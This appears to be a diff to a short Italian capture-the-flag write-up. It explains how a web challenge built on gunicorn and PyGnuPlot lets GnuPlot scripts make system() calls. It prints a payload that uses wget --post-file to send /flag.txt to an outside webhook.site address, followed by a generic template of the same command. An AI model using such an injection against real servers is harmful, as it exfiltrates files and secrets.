@@ -1,3 +1,6 @@
 Pygnuplot accetta chiamate a system e quindi uso wget per mandarmi il file
 
 system("wget --post-file /flag.txt https://webhook.site/cef0c658-4339-4666-b0b2-40642d1766ae")
+
+GnuPlot è un linguaggio di scripting che permette delle syscall, e andando ad analizzare il sito web notiamo che il server si basa su gunicorn come web server e PyGnuPlot per plottare che si poggia su GnuPlot che permette le syscall.
+Quindi facendo una chiamata a system("<comando>") possiamo esfiltrare la flag, per esempio: system("wget --post-file <webhook>")
